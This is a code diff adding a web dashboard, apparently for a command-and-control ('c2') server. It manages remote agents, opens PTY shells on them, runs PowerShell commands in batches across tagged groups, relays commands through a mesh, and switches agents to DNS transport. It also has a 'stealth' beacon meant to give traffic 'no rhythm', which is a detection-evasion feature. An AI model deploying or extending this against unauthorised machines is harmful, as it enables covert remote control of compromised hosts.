+            <div class="section-label">Server</div>
+            <dl class="kv">
+              <dt>Status</dt><dd id="settings-health">—</dd>
+              <dt>Agents</dt><dd id="settings-agents">—</dd>
+              <dt>Downloads</dt><dd id="settings-downloads">—</dd>
+            </dl>
+          </div>
+        </div>
+      </section>
+    </div>
+  </div>
+</div>
+
+<div class="overlay" id="overlay"></div>
+
+<aside class="drawer" id="drawer">
+  <div class="drawer-head">
+    <div>
+      <h3 id="drawer-title">Details</h3>
+      <div class="sub" id="drawer-sub"></div>
+    </div>
+    <button class="icon-btn close" id="drawer-close">
+      <svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6 6 18"/></svg>
+    </button>
+  </div>
+  <div class="drawer-body" id="drawer-body"></div>
+  <div class="drawer-foot" id="drawer-foot"></div>
+</aside>
+
+<div class="dock" id="dock">
+  <div class="dock-head">
+    <span class="title" id="dock-title">Console</span>
+    <span class="log-meta" id="dock-meta"></span>
+    <span class="spacer"></span>
+    <button class="btn ghost" id="dock-clear">Clear</button>
+    <button class="icon-btn" id="dock-close">
+      <svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6 6 18"/></svg>
+    </button>
+  </div>
+  <pre id="dock-output" class="muted">No output yet.</pre>
+</div>
+
+<div class="toasts" id="toasts"></div>
+
+<script>
+"use strict";
+if (location.hash.indexOf("#token=") === 0) {
+  const fragment = decodeURIComponent(location.hash.slice("#token=".length));
+  if (fragment) localStorage.setItem("c2.token", fragment);
+  history.replaceState(null, "", location.pathname + "#/agents");
+}
+const $ = (id) => document.getElementById(id);
+const state = {
+  token: localStorage.getItem("c2.token") || "",
+  view: "agents",
+  filter: "",
+  transport: "",
+  status: "",
+  agents: [],
+  topics: [],
+  downloads: [],
+  provisioning: [],
+  sessions: [],
+  mesh: { node: null, agents: [], peers: [] },
+  tagFilter: "",
+  timer: null,
+};
+
+async function api(path, options = {}) {
+  const response = await fetch(path, {
+    ...options,
+    headers: {
+      Authorization: "Bearer " + state.token,
+      ...(options.body ? { "Content-Type": "application/json" } : {}),
+      ...(options.headers || {}),
+    },
+  });
+  const text = await response.text();
+  let body = null;
+  try { body = text ? JSON.parse(text) : null; } catch (error) { body = text; }
+  if (response.status === 401) { showGate(); throw new Error("unauthorized"); }
+  if (!response.ok) throw new Error((body && body.error) || ("HTTP " + response.status));
+  return body;
+}
+
+function toast(message, kind) {
+  const node = document.createElement("div");
+  node.className = "toast " + (kind || "");
+  node.textContent = message;
+  $("toasts").appendChild(node);
+  setTimeout(() => node.remove(), 4200);
+}
+
+function el(tag, props, children) {
+  const node = document.createElement(tag);
+  for (const [key, value] of Object.entries(props || {})) {
+    if (key === "class") node.className = value;
+    else if (key === "text") node.textContent = value;
+    else if (key.startsWith("on")) node.addEventListener(key.slice(2), value);
+    else if (key === "style") node.setAttribute("style", value);
+    else node.setAttribute(key, value);
+  }
+  for (const child of children || []) if (child) node.appendChild(child);
+  return node;
+}
+
+function cell(row, text, opts) {
+  const options = opts || {};
+  const td = el("td", { class: options.class || "" });
+  if (options.sub) {
+    td.appendChild(document.createTextNode(text));
+    td.appendChild(el("span", { class: "cell-sub", text: options.sub }));
+  } else {
+    td.textContent = text === undefined || text === null ? "" : String(text);
+  }
+  row.appendChild(td);
+  return td;
+}
+
+function statusPill(online) {
+  return el("span", { class: "pill " + (online ? "ok" : "") }, [
+    el("span", { class: "dot " + (online ? "ok" : "") }),
+    document.createTextNode(online ? "online" : "offline"),
+  ]);
+}
+
+function transportPill(transport) {
+  return el("span", { class: "tsp", text: transport || "—" });
+}
+
+function formatBytes(value) {
+  if (value === null || value === undefined) return "—";
+  const units = ["B", "KB", "MB", "GB"];
+  let size = Number(value), unit = 0;
+  while (size >= 1024 && unit < units.length - 1) { size /= 1024; unit++; }
+  return (unit === 0 ? size : size.toFixed(1)) + " " + units[unit];
+}
+
+function timeText(ms) {
+  if (!ms) return "—";
+  return new Date(ms).toLocaleTimeString();
+}
+
+
+function showGate() {
+  $("gate").style.display = "grid";
+  $("gate-token").value = "";
+  setTimeout(() => $("gate-token").focus(), 30);
+}
+function hideGate() { $("gate").style.display = "none"; }
+function setConnection(ok) {
+  $("conn-dot").className = "dot " + (ok ? "ok" : "err");
+  $("conn-text").textContent = ok ? "connected" : "offline";
+}
+
+$("gate-connect").onclick = async () => {
+  const token = $("gate-token").value.trim();
+  if (!token) return;
+  state.token = token;
+  try {
+    await api("/api/health");
+    localStorage.setItem("c2.token", token);
+    $("gate-error").style.display = "none";
+    hideGate();
+    setConnection(true);
+    refreshAll();
+  } catch (error) {
+    $("gate-error").textContent = "Token rejected by the server.";
+    $("gate-error").style.display = "block";
+  }
+};
+$("gate-token").addEventListener("keydown", (event) => {
+  if (event.key === "Enter") $("gate-connect").click();
+});
+$("logout").onclick = () => {
+  localStorage.removeItem("c2.token");
+  state.token = "";
+  if (state.timer) clearInterval(state.timer);
+  setConnection(false);
+  showGate();
+};
+
+
+const VIEW_TITLES = { agents: "Agents", mesh: "Mesh", topics: "Topics", downloads: "Transfers", provisioning: "Provisioning", settings: "Settings" };
+
+function route() {
+  const hash = location.hash.replace("#/", "");
+  const view = VIEW_TITLES[hash] ? hash : "agents";
+  state.view = view;
+  document.querySelectorAll(".view").forEach((node) => node.classList.toggle("active", node.id === "view-" + view));
+  document.querySelectorAll(".nav a").forEach((node) => node.classList.toggle("active", node.dataset.view === view));
+  $("crumb").textContent = VIEW_TITLES[view];
+  if (state.timer) clearInterval(state.timer);
+  state.timer = setInterval(refreshCurrent, 3000);
+  refreshCurrent();
+  refreshAll();
+}
+window.addEventListener("hashchange", route);
+
+$("theme").onclick = () => {
+  const next = document.documentElement.dataset.theme === "dark" ? "light" : "dark";
+  document.documentElement.dataset.theme = next;
+  localStorage.setItem("c2.theme", next);
+};
+$("refresh").onclick = () => refreshAll();
+$("search").addEventListener("input", (event) => {
+  state.filter = event.target.value.trim().toLowerCase();
+  renderAgents();
+});
+
+
+async function refreshAll() {
+  try {
+    const [agents, topics, downloads, provisioning, sessions, health] = await Promise.all([
+      api("/api/agents"),
+      api("/api/topics"),
+      api("/api/downloads"),
+      api("/api/provisioning"),
+      api("/api/sessions"),
+      api("/api/health"),
+    ]);
+    state.agents = agents.agents || [];
+    state.topics = topics.topics || [];
+    state.downloads = downloads.downloads || [];
+    state.provisioning = provisioning.agents || [];
+    state.sessions = sessions.sessions || [];
+    const mesh = await api("/api/mesh").catch(() => null);
+    if (mesh) state.mesh = mesh;
+    renderMesh();
+    setConnection(true);
+    $("nav-agents").textContent = state.agents.length;
+    $("nav-topics").textContent = state.topics.length;
+    $("nav-downloads").textContent = state.downloads.length;
+    $("settings-health").textContent = "ok";
+    $("settings-agents").textContent = String(health.agents === undefined ? state.agents.length : health.agents);
+    $("settings-downloads").textContent = String(health.downloads === undefined ? state.downloads.length : health.downloads);
+    $("build-text").textContent = "rest · gateway · dns";
+    renderAgents();
+    renderTopics();
+    renderDownloads();
+    renderProvisioning();
+    renderSessions();
+  } catch (error) {
+    setConnection(false);
+  }
+}
+
+function refreshCurrent() {
+  if (state.view === "agents") refreshAgents();
+  else if (state.view === "mesh") refreshMesh();
+  else if (state.view === "topics") refreshTopics();
+  else if (state.view === "downloads") refreshDownloads();
+  else if (state.view === "provisioning") refreshProvisioning();
+}
+
+async function refreshAgents() {
+  try {
+    const agents = await api("/api/agents");
+    state.agents = agents.agents || [];
+    $("nav-agents").textContent = state.agents.length;
+    renderAgents();
+  } catch (error) {  }
+}
+async function refreshTopics() {
+  try {
+    const topics = await api("/api/topics");
+    state.topics = topics.topics || [];
+    $("nav-topics").textContent = state.topics.length;
+    renderTopics();
+  } catch (error) {  }
+}
+async function refreshDownloads() {
+  try {
+    const downloads = await api("/api/downloads");
+    state.downloads = downloads.downloads || [];
+    $("nav-downloads").textContent = state.downloads.length;
+    renderDownloads();
+  } catch (error) {  }
+}
+async function refreshProvisioning() {
+  try {
+    const [provisioning, sessions] = await Promise.all([
+      api("/api/provisioning"),
+      api("/api/sessions"),
+    ]);
+    state.provisioning = provisioning.agents || [];
+    state.sessions = sessions.sessions || [];
+    const mesh = await api("/api/mesh").catch(() => null);
+    if (mesh) state.mesh = mesh;
+    renderMesh();
+    renderProvisioning();
+    renderSessions();
+  } catch (error) {  }
+}
+
+
+function fleetTags() {
+  const counts = new Map();
+  for (const agent of state.agents) {
+    for (const tag of agent.tags || []) counts.set(tag, (counts.get(tag) || 0) + 1);
+  }
+  return [...counts.entries()].sort((left, right) => right[1] - left[1] || left[0].localeCompare(right[0]));
+}
+
+function renderFleetBar() {
+  const bar = $("fleet-bar");
+  const online = state.agents.filter((agent) => agent.online).length;
+  const untagged = state.agents.filter((agent) => !(agent.tags || []).length).length;
+  const chip = (key, label, count) => el("button", {
+    class: "fleet-chip" + (state.tagFilter === key ? " on" : ""),
+    onclick: () => { state.tagFilter = state.tagFilter === key ? "" : key; renderAgents(); renderFleetBar(); },
+  }, [el("span", { text: label }), el("span", { class: "count", text: String(count) })]);
+  bar.replaceChildren();
+  bar.appendChild(chip("", "All", state.agents.length));
+  bar.appendChild(chip("__online__", "Online", online));
+  bar.appendChild(chip("__untagged__", "Untagged", untagged));
+  for (const [tag, count] of fleetTags()) bar.appendChild(chip(tag, tag, count));
+}
+
+function visibleAgents() {
+  return state.agents.filter((agent) => {
+    if (state.transport && String(agent.transport).indexOf(state.transport) !== 0) return false;
+    if (state.tagFilter === "__online__" && !agent.online) return false;
+    if (state.tagFilter === "__untagged__" && (agent.tags || []).length) return false;
+    if (state.tagFilter && state.tagFilter !== "__online__" && state.tagFilter !== "__untagged__"
+      && !(agent.tags || []).includes(state.tagFilter)) return false;
+    if (state.status === "online" && !agent.online) return false;
+    if (state.status === "offline" && agent.online) return false;
+    if (state.filter) {
+      const haystack = [agent.id, agent.host, agent.user, agent.os, (agent.tags || []).join(" ")]
+        .join(" ").toLowerCase();
+      if (haystack.indexOf(state.filter) === -1) return false;
+    }
+    return true;
+  });
+}
+
+function renderAgents() {
+  const rows = visibleAgents();
+  const body = $("agents-table").querySelector("tbody");
+  body.replaceChildren();
+  for (const agent of rows) {
+    const row = el("tr");
+    cell(row, agent.id, { class: "cell-id" });
+    cell(row, agent.host, { sub: agent.os });
+    cell(row, agent.user);
+    cell(row, "").appendChild(transportPill(agent.transport));
+    const status = cell(row, "");
+    status.appendChild(statusPill(agent.online));
+    if (agent.beacon) status.appendChild(el("span", { class: "tag", text: "beacon", style: "margin-left:6px" }));
+    const tags = cell(row, "");
+    for (const tag of agent.tags || []) tags.appendChild(el("span", { class: "tag", text: tag }));
+    const actions = el("td", { class: "row-actions" });
+    actions.appendChild(el("button", {
+      class: "btn", text: "Open",
+      onclick: (event) => { event.stopPropagation(); openAgent(agent); },
+    }));
+    row.appendChild(actions);
+    row.addEventListener("click", () => openAgent(agent));
+    body.appendChild(row);
+  }
+  renderFleetBar();
+  const online = state.agents.filter((agent) => agent.online).length;
+  $("agents-meta").textContent = state.agents.length + " agents · " + online + " online";
+  $("agents-count").textContent = rows.length === state.agents.length ? "" : rows.length + " shown";
+  $("agents-empty").style.display = rows.length ? "none" : "block";
+}
+
+
+function openDrawer(title, subtitle, body, foot) {
+  $("drawer-title").textContent = title;
+  $("drawer-sub").textContent = subtitle || "";
+  $("drawer-body").replaceChildren(body);
+  $("drawer-foot").replaceChildren.apply($("drawer-foot"), foot || []);
+  $("drawer").classList.add("open");
+  $("overlay").classList.add("on");
+}
+function closeDrawer() {
+  closeTerminal();
+  $("drawer").classList.remove("open");
+  $("overlay").classList.remove("on");
+}
+$("drawer-close").onclick = closeDrawer;
+$("overlay").onclick = closeDrawer;
+
+async function openAgent(agent) {
+  const body = el("div");
+  const kv = el("dl", { class: "kv" });
+  const add = (key, value) => {
+    kv.appendChild(el("dt", { text: key }));
+    kv.appendChild(el("dd", { text: value === undefined || value === null || value === "" ? "—" : String(value) }));
+  };
+  add("Agent", agent.id);
+  add("Host", agent.host);
+  add("User", agent.user);
+  add("OS", agent.os);
+  add("Transport", agent.transport);
+  add("Status", agent.online ? "online" : "offline");
+  body.appendChild(kv);
+
+  body.appendChild(el("div", { class: "section-label", text: "Transport" }));
+  const seg = el("div", { class: "segmented" });
+  for (const kind of ["ws", "poll", "dns"]) {
+    seg.appendChild(el("button", {
+      class: String(agent.transport || "").indexOf(kind) === 0 ? "on" : "",
+      text: kind,
+      onclick: () => reconfigure(agent.id, kind),
+    }));
+  }
+  body.appendChild(seg);
+
+  body.appendChild(el("div", { class: "section-label", text: "Tags" }));
+  body.appendChild(tagEditor(agent));
+
+  body.appendChild(el("div", { class: "section-label", text: "Offline beacon" }));
+  body.appendChild(beaconEditor(agent));
+
+  body.appendChild(el("div", { class: "section-label", text: "Terminal" }));
+  const terminalMount = el("div");
+  body.appendChild(terminalMount);
+
+  body.appendChild(el("div", { class: "section-label", text: "Subscriptions" }));
+  const subs = el("div", { class: "muted", text: "loading…" });
+  body.appendChild(subs);
+  api("/api/agents/" + encodeURIComponent(agent.id) + "/subscriptions")
+    .then((data) => {
+      subs.replaceChildren();
+      for (const topic of data.topics || []) subs.appendChild(el("span", { class: "tag", text: topic }));
+      if (!(data.topics || []).length) subs.textContent = "none";
+    })
+    .catch(() => { subs.textContent = "—"; });
+
+  openDrawer(agent.id, agent.host + " · " + (agent.online ? "online" : "offline"), body, [
+    el("button", {
+      class: "btn danger", text: "Uninstall",
+      onclick: async () => {
+        if (!confirm("Remove " + agent.id + " from the server and delete its local key?")) return;
+        try {
+          await api("/api/agents/" + encodeURIComponent(agent.id) + "/uninstall", {
+            method: "POST",
+            body: JSON.stringify({}),
+          });
+          toast(agent.id + ": uninstalled", "ok");
+          closeDrawer();
+          refreshAll();
+        } catch (error) { toast("Uninstall failed: " + error.message, "err"); }
+      },
+    }),
+    el("span", { style: "flex:1" }),
+    el("button", { class: "btn", text: "Close", onclick: closeDrawer }),
+  ]);
+  
+  setTimeout(() => mountTerminal(terminalMount, agent), 60);
+}
+
+async function reconfigure(agentId, transport) {
+  try {
+    const result = await api("/api/agents/" + encodeURIComponent(agentId) + "/reconfigure", {
+      method: "POST",
+      body: JSON.stringify({ transport }),
+    });
+    toast(agentId + ": " + result.requested + " → " + result.transport + (result.pushed ? " (pushed)" : " (stored)"), "ok");
+    closeDrawer();
+    refreshAgents();
+    refreshProvisioning();
+  } catch (error) {
+    toast("Transport change failed: " + error.message, "err");
+  }
+}
+
+
+function tagEditor(agent) {
+  const wrap = el("div");
+  const chips = el("div", { style: "display:flex;gap:6px;flex-wrap:wrap;margin-bottom:8px" });
+  const render = () => {
+    chips.replaceChildren();
+    for (const tag of agent.tags || []) {
+      const chip = el("span", { class: "tag" }, [
+        el("span", { text: tag }),
+        el("button", {
+          class: "tag-x", text: "×", style: "margin-left:6px;border:0;background:none;cursor:pointer;color:inherit",
+          onclick: () => saveTags(agent.id, (agent.tags || []).filter((value) => value !== tag)),
+        }),
+      ]);
+      chips.appendChild(chip);
+    }
+    if (!(agent.tags || []).length) chips.appendChild(el("span", { class: "muted", text: "no tags" }));
+  };
+  render();
+  wrap.appendChild(chips);
+  const row = el("div", { style: "display:flex;gap:6px" });
+  const input = el("input", { class: "input", placeholder: "add tag", style: "flex:1" });
+  const add = el("button", {
+    class: "btn", text: "Add",
+    onclick: () => {
+      const tag = input.value.trim().toLowerCase();
+      if (!tag) return;
+      const next = Array.from(new Set([...(agent.tags || []), tag]));
+      saveTags(agent.id, next);
+    },
+  });
+  input.addEventListener("keydown", (event) => { if (event.key === "Enter") add.click(); });
+  row.appendChild(input);
+  row.appendChild(add);
+  wrap.appendChild(row);
+  return wrap;
+}
+
+async function saveTags(agentId, tags) {
+  try {
+    await api("/api/agents/" + encodeURIComponent(agentId) + "/tags", {
+      method: "POST",
+      body: JSON.stringify({ tags }),
+    });
+    toast("tags updated", "ok");
+    await refreshAgents();
+    const updated = state.agents.find((agent) => agent.id === agentId);
+    if (updated) openAgent(updated);
+  } catch (error) { toast("Tags failed: " + error.message, "err"); }
+}
+
+
+function beaconEditor(agent) {
+  const wrap = el("div");
+  let mode = agent.beaconMode === "stealth" ? "stealth" : "periodic";
+  const seg = el("div", { class: "segmented" });
+  const buttons = {};
+  for (const kind of ["periodic", "stealth"]) {
+    buttons[kind] = el("button", {
+      class: mode === kind ? "on" : "",
+      text: kind,
+      onclick: () => {
+        mode = kind;
+        for (const key of Object.keys(buttons)) buttons[key].className = key === mode ? "on" : "";
+      },
+    });
+    seg.appendChild(buttons[kind]);
+  }
+  wrap.appendChild(el("div", { class: "field" }, [el("label", { text: "Mode" }), seg]));
+  const secs = el("input", { class: "input", type: "number", min: "5", max: "86400", value: String(agent.beaconSecs || 60) });
+  wrap.appendChild(el("div", { class: "field", style: "margin-top:10px" }, [
+    el("label", { text: "Interval (seconds)" }),
+    secs,
+  ]));
+  wrap.appendChild(el("p", { class: "muted", text: "Sent only while no channel is up. Stealth pings at random moments so the traffic has no rhythm." }));
+  const apply = el("button", { class: "btn", text: "Apply beacon" });
+  apply.onclick = async () => {
+    try {
+      await api("/api/agents/" + encodeURIComponent(agent.id) + "/beacon", {
+        method: "POST",
+        body: JSON.stringify({ mode, intervalSec: Number(secs.value) || 60 }),
+      });
+      toast(agent.id + ": beacon " + mode, "ok");
+      refreshAgents();
+    } catch (error) { toast("Beacon update failed: " + error.message, "err"); }
+  };
+  wrap.appendChild(apply);
+  return wrap;
+}
+
+
+let activeTerm = null;
+
+function closeTerminal() {
+  if (!activeTerm) return;
+  try { if (activeTerm.socket) activeTerm.socket.close(); } catch (error) {  }
+  try { activeTerm.term.dispose(); } catch (error) {  }
+  activeTerm = null;
+}
+
+function newTerminal(convertEol) {
+  const term = new Terminal({
+    convertEol,
+    cursorBlink: true,
+    fontSize: 12.5,
+    fontFamily: '"Cascadia Mono", "JetBrains Mono", Consolas, monospace',
+    theme: { background: "#0b0f16", foreground: "#d7dee9", cursor: "#7aa2ff", selectionBackground: "#25324a" },
+    scrollback: 4000,
+  });
+  const fit = new FitAddon.FitAddon();
+  term.loadAddon(fit);
+  return { term, fit };
+}
+
+function mountTerminal(mount, agent) {
+  closeTerminal();
+  const isPty = String(agent.transport || "").indexOf("ws") === 0;
+  const bar = el("div", { class: "term-bar" });
+  const badge = el("span", { class: "tag", text: isPty ? "pty" : "line" });
+  bar.appendChild(badge);
+  const hint = el("span", { class: "muted", text: isPty ? "interactive shell over websocket" : "command / response over " + agent.transport });
+  bar.appendChild(hint);
+  const spacer = el("span", { class: "spacer" });
+  bar.appendChild(spacer);
+  const wrap = el("div", { class: "term-wrap" });
+  const connect = el("button", { class: "btn primary", text: isPty ? "Open PTY" : "Connect" });
+  bar.appendChild(connect);
+  mount.appendChild(bar);
+  mount.appendChild(wrap);
+
+  const { term, fit } = newTerminal(!isPty);
+  term.open(wrap);
+  try { fit.fit(); } catch (error) {  }
+  window.addEventListener("resize", () => { try { fit.fit(); } catch (error) {  } });
+  term.writeln("\x1b[2m" + agent.id + " · " + agent.transport + "\x1b[0m");
+  if (!agent.online) {
+    term.writeln("\x1b[33magent is offline\x1b[0m");
+  } else if (!isPty) {
+    term.writeln("\x1b[2mtype a command, Enter runs it on the agent\x1b[0m");
+    startLineConsole(term, agent);
+    connect.textContent = "Clear";
+    connect.onclick = () => term.clear();
+    connect.classList.remove("primary");
+  }
+  activeTerm = { term, socket: null };
+
+  if (isPty) {
+    connect.onclick = () => {
+      if (!agent.online) { toast("agent is offline"); return; }
+      startPty(term, fit, agent, connect, badge);
+    };
+  }
+}
+
+function startLineConsole(term, agent) {
+  let buffer = "";
+  const prompt = () => term.write("\r\n\x1b[36m$\x1b[0m ");
+  prompt();
+  term.onData(async (data) => {
+    for (const ch of data) {
+      if (ch === "\r") {
+        const command = buffer.trim();
+        buffer = "";
+        if (!command) { prompt(); continue; }
+        term.write("\r\n");
+        await execLine(term, agent.id, command);
+        prompt();
+      } else if (ch === "\u007f") {
+        if (buffer) { buffer = buffer.slice(0, -1); term.write("\b \b"); }
+      } else if (ch >= " ") {
+        buffer += ch;
+        term.write(ch);
+      }
+    }
+  });
+}
+
+async function execLine(term, agentId, command) {
+  try {
+    const result = await api("/api/agents/" + encodeURIComponent(agentId) + "/run", {
+      method: "POST",
+      body: JSON.stringify({ cmd: command }),
+    });
+    const finished = await waitTask(result.task);
+    if (!finished) { term.writeln("\x1b[31mtimeout waiting for the agent\x1b[0m"); return; }
+    const output = String(finished.output || "").replace(/\r\n/g, "\n").replace(/\n/g, "\r\n");
+    if (output) term.write(output);
+    if (!output.endsWith("\r\n") && output) term.write("\r\n");
+    term.writeln("\x1b[2m[" + finished.state + " · exit " + (finished.exitCode === null ? "-" : finished.exitCode) + "]\x1b[0m");
+  } catch (error) {
+    term.writeln("\x1b[31m" + error.message + "\x1b[0m");
+  }
+}
+
+function startPty(term, fit, agent, button, badge) {
+  try { fit.fit(); } catch (error) {  }
+  const scheme = location.protocol === "https:" ? "wss" : "ws";
+  const url = scheme + "://" + location.host + "/api/agents/" + encodeURIComponent(agent.id) +
+    "/pty?token=" + encodeURIComponent(state.token) + "&cols=" + term.cols + "&rows=" + term.rows;
+  const socket = new WebSocket(url);
+  socket.binaryType = "arraybuffer";
+  if (activeTerm) activeTerm.socket = socket;
+  button.textContent = "Disconnect";
+  button.classList.remove("primary");
+  button.onclick = () => socket.close();
+  socket.onopen = () => {
+    badge.textContent = "pty live";
+    term.focus();
+  };
+  socket.onmessage = (event) => {
+    if (typeof event.data === "string") {
+      try {
+        const value = JSON.parse(event.data);
+        if (value.type === "admin-session-mode") {
+          term.writeln("\r\n\x1b[33mtransport changed to " + value.transport + " (" + value.mode + "); reopening the terminal\x1b[0m");
+          socket.close();
+          setTimeout(() => refreshAgents(), 400);
+        }
+      } catch (error) {  }
+      return;
+    }
+    term.write(new Uint8Array(event.data));
+  };
+  socket.onclose = () => {
+    button.textContent = "Open PTY";
+    button.classList.add("primary");
+    badge.textContent = "pty";
+    button.onclick = () => startPty(term, fit, state.agents.find((row) => row.id === agent.id) || agent, button, badge);
+    term.writeln("\r\n\x1b[2m[session closed]\x1b[0m");
+  };
+  socket.onerror = () => term.writeln("\r\n\x1b[31m[terminal connection failed]\x1b[0m");
+  term.onData((data) => { if (socket.readyState === WebSocket.OPEN) socket.send(new TextEncoder().encode(data)); });
+  term.onResize(({ cols, rows }) => {
+    if (socket.readyState === WebSocket.OPEN) socket.send(JSON.stringify({ type: "resize", cols, rows }));
+  });
+}
+
+
+function dockOpen(title, meta) {
+  $("dock-title").textContent = title;
+  $("dock-meta").textContent = meta || "";
+  $("dock").classList.add("open");
+}
+$("dock-close").onclick = () => $("dock").classList.remove("open");
+$("dock-clear").onclick = () => { $("dock-output").textContent = ""; };
+
+async function waitTask(task) {
+  for (let attempt = 0; attempt < 200; attempt++) {
+    await new Promise((resolve) => setTimeout(resolve, 350));
+    const result = await api("/api/tasks/" + task);
+    if (["done", "error", "timeout", "unknown"].indexOf(result.state) !== -1) return result;
+  }
+  return null;
+}
+
+async function runOn(agentId, cmd) {
+  if (!cmd) { toast("Command is empty"); return; }
+  try {
+    const result = await api("/api/agents/" + encodeURIComponent(agentId) + "/run", {
+      method: "POST",
+      body: JSON.stringify({ cmd }),
+    });
+    dockOpen("task #" + result.task + " · " + agentId, "running");
+    const output = $("dock-output");
+    output.textContent = "$ " + cmd + "\n";
+    output.className = "muted";
+    const finished = await waitTask(result.task);
+    if (!finished) { $("dock-meta").textContent = "timed out waiting"; return; }
+    $("dock-meta").textContent = finished.state + " · exit " + (finished.exitCode === null ? "-" : finished.exitCode);
+    output.textContent = "$ " + cmd + "\n\n" + (finished.output || "") +
+      "\n[" + finished.state + " · exit " + (finished.exitCode === null ? "-" : finished.exitCode) + "]";
+    output.className = "";
+  } catch (error) {
+    toast("Command failed: " + error.message, "err");
+  }
+}
+
+$("agents-all-run").onclick = () => {
+  const target = state.tagFilter === "__online__" ? "" : state.tagFilter;
+  const group = target === "" ? "all agents" : target === "__untagged__" ? "untagged agents" : "tag · " + target;
+  const body = el("div");
+  const cmd = el("textarea", { class: "input", placeholder: "PowerShell command for the group" });
+  body.appendChild(el("div", { class: "field" }, [
+    el("label", { text: "Command" }),
+    cmd,
+  ]));
+  const count = visibleAgents().length;
+  openDrawer("Run on " + group, count + " target" + (count === 1 ? "" : "s"), body, [
+    el("button", { class: "btn", text: "Cancel", onclick: closeDrawer }),
+    el("button", {
+      class: "btn primary", text: "Run", onclick: async () => {
+        const command = cmd.value.trim();
+        if (!command) return;
+        closeDrawer();
+        try {
+          const result = await api("/api/batch", {
+            method: "POST",
+            body: JSON.stringify({ cmd: command, target: target || "all" }),
+          });
+          if (!result.batch) { toast("No agents to run on"); return; }
+          dockOpen("batch #" + result.batch, result.agents + " agents");
+          $("dock-output").textContent = "$ " + command + "\n";
+          for (let attempt = 0; attempt < 200; attempt++) {
+            await new Promise((resolve) => setTimeout(resolve, 500));
+            const summary = await api("/api/batches/" + result.batch);
+            const rows = summary.rows || [];
+            const done = rows.every((row) => ["done", "error", "timeout", "unknown"].indexOf(row.state) !== -1);
+            if (done) {
+              $("dock-meta").textContent = rows.length + " results";
+              $("dock-output").textContent = "$ " + command + "\n\n" + rows.map((row) =>
+                "— " + row.agent + " [" + row.state + " · exit " + (row.exitCode === null ? "-" : row.exitCode) + "]\n" + (row.output || "")
+              ).join("\n");
+              return;
+            }
+          }
+        } catch (error) {
+          toast("Batch failed: " + error.message, "err");
+        }
+      },
+    }),
+  ]);
+};
+
+$("mesh-refresh").onclick = () => refreshMesh();
+
+async function refreshMesh() {
+  try {
+    state.mesh = await api("/api/mesh");
+    renderMesh();
+  } catch (error) {  }
+}
+
+function renderMesh() {
+  const data = state.mesh || {};
+  const root = $("mesh-nodes");
+  root.replaceChildren();
+  const nodes = [];
+  if (data.node) {
+    nodes.push({ node: data.node, local: true, online: true, gateway: "", ui: location.host, agents: data.agents || [] });
+  }
+  for (const peer of data.peers || []) nodes.push({ ...peer, local: false });
+  $("nav-mesh").textContent = String(nodes.length);
+  $("mesh-meta").textContent = nodes.length
+    ? nodes.length + " node" + (nodes.length === 1 ? "" : "s") + " · " + nodes.reduce((sum, node) => sum + (node.agents || []).length, 0) + " agents"
+    : "—";
+  $("mesh-empty").style.display = nodes.length ? "none" : "block";
+  for (const node of nodes) {
+    const card = el("div", { class: "tile", style: "margin-bottom:14px" });
+    const head = el("div", { class: "tile-head" });
+    head.appendChild(el("h2", { text: node.local ? node.node + " (this node)" : node.node }));
+    head.appendChild(statusPill(node.local ? true : node.online));
+    head.appendChild(el("span", { class: "muted", style: "margin-left:auto", text: (node.gateway || "") + (node.ui ? "  ·  ui " + node.ui : "") }));
+    card.appendChild(head);
+    const table = el("table");
+    const thead = el("thead");
+    const headRow = el("tr");
+    for (const label of ["Agent", "Host", "Transport", "Status", ""]) {
+      headRow.appendChild(el("th", { text: label }));
+    }
+    thead.appendChild(headRow);
+    table.appendChild(thead);
+    const tbody = el("tbody");
+    for (const agent of node.agents || []) {
+      const row = el("tr");
+      cell(row, agent.id, { class: "cell-id" });
+      cell(row, agent.host || "");
+      cell(row, "").appendChild(transportPill(agent.transport));
+      cell(row, "").appendChild(statusPill(agent.online));
+      const actions = el("td", { class: "row-actions" });
+      actions.appendChild(el("button", {
+        class: "btn", text: "Run",
+        onclick: () => meshRun(node.node, agent.id),
+      }));
+      row.appendChild(actions);
+      tbody.appendChild(row);
+    }
+    if (!(node.agents || []).length) {
+      const row = el("tr");
+      const empty = el("td", { colspan: "5", class: "muted", text: "no agents on this node" });
+      row.appendChild(empty);
+      tbody.appendChild(row);
+    }
+    table.appendChild(tbody);
+    card.appendChild(table);
+    root.appendChild(card);
+  }
+}
+
+function meshRun(node, agentId) {
+  const body = el("div");
+  const cmd = el("textarea", { class: "input", placeholder: "PowerShell command" });
+  body.appendChild(el("div", { class: "field" }, [el("label", { text: "Command on " + agentId + " @ " + node }), cmd]));
+  openDrawer("Mesh command", node + " · " + agentId, body, [
+    el("button", { class: "btn", text: "Cancel", onclick: closeDrawer }),
+    el("button", {
+      class: "btn primary", text: "Run", onclick: async () => {
+        const command = cmd.value.trim();
+        if (!command) return;
+        closeDrawer();
+        try {
+          const started = await api("/api/mesh/" + encodeURIComponent(node) + "/run", {
+            method: "POST",
+            body: JSON.stringify({ agent: agentId, cmd: command }),
+          });
+          dockOpen("mesh task #" + started.task + " · " + node, "running");
+          $("dock-output").textContent = "$ " + command + "\n";
+          for (let attempt = 0; attempt < 200; attempt++) {
+            await new Promise((resolve) => setTimeout(resolve, 400));
+            const status = await api("/api/mesh/" + encodeURIComponent(node) + "/tasks/" + started.task);
+            if (["done", "error", "timeout", "unknown"].indexOf(status.state) !== -1) {
+              $("dock-meta").textContent = node + " · " + status.state + " · exit " + (status.exitCode === null ? "-" : status.exitCode);
+              $("dock-output").textContent = "$ " + command + "\n\n" + (status.output || "");
+              return;
+            }
+          }
+        } catch (error) {
+          toast("Mesh command failed: " + error.message, "err");
+        }
+      },
+    }),
+  ]);
+}
+
+$("agents-filter").onchange = (event) => { state.transport = event.target.value; renderAgents(); };
+$("agents-status").onchange = (event) => { state.status = event.target.value; renderAgents(); };
+$("agents-list").onclick = () => refreshAll();
+
+
+function renderTopics() {
+  const body = $("topics-table").querySelector("tbody");
+  body.replaceChildren();
+  for (const topic of state.topics) {
+    const row = el("tr");
+    cell(row, topic.topic, { class: "cell-id" });
+    cell(row, String(topic.messages), { class: "right nu" });
+    cell(row, "#" + topic.latest, { class: "right nu" });
+    cell(row, String(topic.subscribers), { class: "right nu" });
+    const actions = el("td", { class: "row-actions" });
+    actions.appendChild(el("button", {
+      class: "btn", text: "Messages",
+      onclick: (event) => { event.stopPropagation(); openTopic(topic.topic); },
+    }));
